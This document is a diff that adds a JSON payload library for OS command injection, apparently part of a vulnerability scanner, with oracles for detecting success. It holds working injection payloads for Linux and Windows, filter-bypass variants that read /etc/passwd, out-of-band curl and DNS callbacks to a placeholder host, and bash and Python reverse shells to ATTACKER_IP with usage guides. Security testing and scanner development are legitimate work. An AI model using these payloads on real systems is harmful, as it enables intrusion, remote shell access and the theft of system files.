@@ -1,0 +1,435 @@
+{
+  "schema_version": 2,
+  "category": "command_injection",
+  "name": "OS Command Injection",
+  "payloads": [
+    {
+      "id": "cmd_semicolon_id",
+      "payload": ";id",
+      "os": [
+        "linux",
+        "macos"
+      ],
+      "contexts": [
+        "plain"
+      ],
+      "severity": "critical",
+      "tags": [
+        "baseline",
+        "separator"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "uid=\\d+\\([^)]+\\)\\s+gid=\\d+"
+      },
+      "name": "Semicolon separator + id"
+    },
+    {
+      "id": "cmd_and_whoami",
+      "payload": "&&whoami",
+      "os": [
+        "linux",
+        "macos",
+        "windows"
+      ],
+      "contexts": [
+        "plain"
+      ],
+      "severity": "critical",
+      "tags": [
+        "baseline",
+        "separator"
+      ],
+      "oracle": {
+        "type": "marker_reflection",
+        "markers": [
+          "root",
+          "www-data",
+          "nginx",
+          "apache",
+          "node",
+          "ubuntu",
+          "sentinel"
+        ]
+      },
+      "name": "&& separator + whoami"
+    },
+    {
+      "id": "cmd_pipe_uname",
+      "payload": "|uname -a",
+      "os": [
+        "linux",
+        "macos"
+      ],
+      "contexts": [
+        "plain"
+      ],
+      "severity": "critical",
+      "tags": [
+        "baseline",
+        "separator"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "Linux \\S+ \\d+\\.\\d+|Darwin Kernel Version"
+      },
+      "name": "Pipe separator + uname -a"
+    },
+    {
+      "id": "cmd_backtick_id",
+      "payload": "`id`",
+      "os": [
+        "linux",
+        "macos"
+      ],
+      "contexts": [
+        "plain"
+      ],
+      "severity": "high",
+      "tags": [
+        "substitution"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "uid=\\d+"
+      },
+      "name": "Backtick substitution"
+    },
+    {
+      "id": "cmd_dollar_paren_id",
+      "payload": "$(id)",
+      "os": [
+        "linux",
+        "macos"
+      ],
+      "contexts": [
+        "plain"
+      ],
+      "severity": "high",
+      "tags": [
+        "substitution"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "uid=\\d+"
+      },
+      "name": "$() substitution"
+    },
+    {
+      "id": "cmd_newline_id",
+      "payload": "%0aid",
+      "os": [
+        "linux",
+        "macos"
+      ],
+      "contexts": [
+        "plain"
+      ],
+      "severity": "high",
+      "tags": [
+        "separator",
+        "waf-bypass"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "uid=\\d+"
+      },
+      "name": "Newline separator (no shell metachar filter)",
+      "bypass_techniques": [
+        "whitespace_substitution"
+      ]
+    },
+    {
+      "id": "cmd_windows_and_dir",
+      "payload": "& dir C:\\",
+      "os": [
+        "windows"
+      ],
+      "contexts": [
+        "plain"
+      ],
+      "severity": "critical",
+      "tags": [
+        "baseline",
+        "windows"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "Volume in drive|Directory of"
+      },
+      "name": "Windows & + dir"
+    },
+    {
+      "id": "cmd_windows_pipe_type",
+      "payload": "| type C:\\Windows\\win.ini",
+      "os": [
+        "windows"
+      ],
+      "contexts": [
+        "plain"
+      ],
+      "severity": "critical",
+      "tags": [
+        "windows"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "\\[fonts\\]|\\[extensions\\]"
+      },
+      "name": "Windows pipe + type win.ini"
+    },
+    {
+      "id": "cmd_windows_powershell",
+      "payload": ";powershell -c \"[System.Environment]::UserName\"",
+      "os": [
+        "windows"
+      ],
+      "contexts": [
+        "plain"
+      ],
+      "severity": "high",
+      "tags": [
+        "windows",
+        "powershell"
+      ],
+      "oracle": {
+        "type": "marker_reflection",
+        "markers": [
+          "Administrator",
+          "User",
+          "SYSTEM"
+        ]
+      },
+      "name": "PowerShell username probe"
+    },
+    {
+      "id": "cmd_sleep_linux",
+      "payload": ";sleep 5;#",
+      "os": [
+        "linux",
+        "macos"
+      ],
+      "contexts": [
+        "plain"
+      ],
+      "severity": "high",
+      "tags": [
+        "time-delay",
+        "blind"
+      ],
+      "oracle": {
+        "type": "time_delay",
+        "seconds": 5
+      },
+      "name": "Blind: sleep 5"
+    },
+    {
+      "id": "cmd_sleep_ping",
+      "payload": ";ping -c 5 127.0.0.1;#",
+      "os": [
+        "linux",
+        "macos"
+      ],
+      "contexts": [
+        "plain"
+      ],
+      "severity": "high",
+      "tags": [
+        "time-delay",
+        "blind",
+        "no-sleep"
+      ],
+      "oracle": {
+        "type": "time_delay",
+        "seconds": 4
+      },
+      "name": "Blind: ping (SLEEP blacklisted)",
+      "bypass_techniques": [
+        "command_substitution"
+      ]
+    },
+    {
+      "id": "cmd_timeout_linux",
+      "payload": "|timeout 5 /bin/sh",
+      "os": [
+        "linux"
+      ],
+      "contexts": [
+        "plain"
+      ],
+      "severity": "high",
+      "tags": [
+        "time-delay",
+        "blind",
+        "no-sleep"
+      ],
+      "oracle": {
+        "type": "time_delay",
+        "seconds": 5
+      },
+      "name": "Blind: timeout (no sleep keyword)",
+      "bypass_techniques": [
+        "command_substitution"
+      ]
+    },
+    {
+      "id": "cmd_oob_curl",
+      "payload": ";curl http://CANARY/#",
+      "os": [
+        "linux",
+        "macos"
+      ],
+      "contexts": [
+        "plain"
+      ],
+      "severity": "high",
+      "tags": [
+        "oob",
+        "blind"
+      ],
+      "oracle": {
+        "type": "oob"
+      },
+      "name": "OOB: curl canary",
+      "description": "Replace CANARY with the OOB listener host before sending."
+    },
+    {
+      "id": "cmd_oob_nslookup",
+      "payload": ";nslookup CANARY",
+      "os": [
+        "linux",
+        "macos",
+        "windows"
+      ],
+      "contexts": [
+        "plain"
+      ],
+      "severity": "high",
+      "tags": [
+        "oob",
+        "dns",
+        "blind"
+      ],
+      "oracle": {
+        "type": "oob"
+      },
+      "name": "OOB: DNS lookup canary",
+      "description": "Works when egress HTTP is blocked; replace CANARY with the listener subdomain."
+    },
+    {
+      "id": "cmd_ifs_bypass",
+      "payload": ";cat${IFS}/etc/passwd",
+      "os": [
+        "linux",
+        "macos"
+      ],
+      "contexts": [
+        "plain"
+      ],
+      "severity": "high",
+      "tags": [
+        "waf-bypass",
+        "space-filter"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "root:.*:0:0:"
+      },
+      "name": "Space filter bypass with ${IFS}",
+      "bypass_techniques": [
+        "ifs_substitution"
+      ]
+    },
+    {
+      "id": "cmd_brace_bypass",
+      "payload": ";{cat,/etc/passwd}",
+      "os": [
+        "linux"
+      ],
+      "contexts": [
+        "plain"
+      ],
+      "severity": "high",
+      "tags": [
+        "waf-bypass",
+        "space-filter"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "root:.*:0:0:"
+      },
+      "name": "Space filter bypass with brace expansion",
+      "bypass_techniques": [
+        "brace_expansion"
+      ]
+    },
+    {
+      "id": "cmd_wildcard_bypass",
+      "payload": ";/???/c?t /etc/passwd",
+      "os": [
+        "linux"
+      ],
+      "contexts": [
+        "plain"
+      ],
+      "severity": "medium",
+      "tags": [
+        "waf-bypass",
+        "keyword-filter"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "root:.*:0:0:"
+      },
+      "name": "Keyword filter bypass with glob wildcards",
+      "bypass_techniques": [
+        "glob_expansion"
+      ]
+    },
+    {
+      "id": "cmd_legacy_reverse_shell_bash",
+      "payload": "bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1",
+      "os": [
+        "linux",
+        "macos"
+      ],
+      "contexts": [
+        "plain"
+      ],
+      "severity": "critical",
+      "tags": [
+        "reverse-shell",
+        "manual",
+        "legacy"
+      ],
+      "oracle": {
+        "type": "manual"
+      },
+      "name": "Bash reverse shell template",
+      "usage_guide": "Replace the host placeholder, start a listener first; this establishes a shell, not a proof."
+    },
+    {
+      "id": "cmd_legacy_reverse_shell_python",
+      "payload": "python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"ATTACKER_IP\",4444));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call([\"/bin/sh\",\"-i\"]);'",
+      "os": [
+        "linux",
+        "macos",
+        "windows"
+      ],
+      "contexts": [
+        "plain"
+      ],
+      "severity": "critical",
+      "tags": [
+        "reverse-shell",
+        "manual",
+        "legacy"
+      ],
+      "oracle": {
+        "type": "manual"
+      },
+      "name": "Python reverse shell template",
+      "usage_guide": "Replace the host/port placeholders, start a listener first."
+    }
+  ]
+}
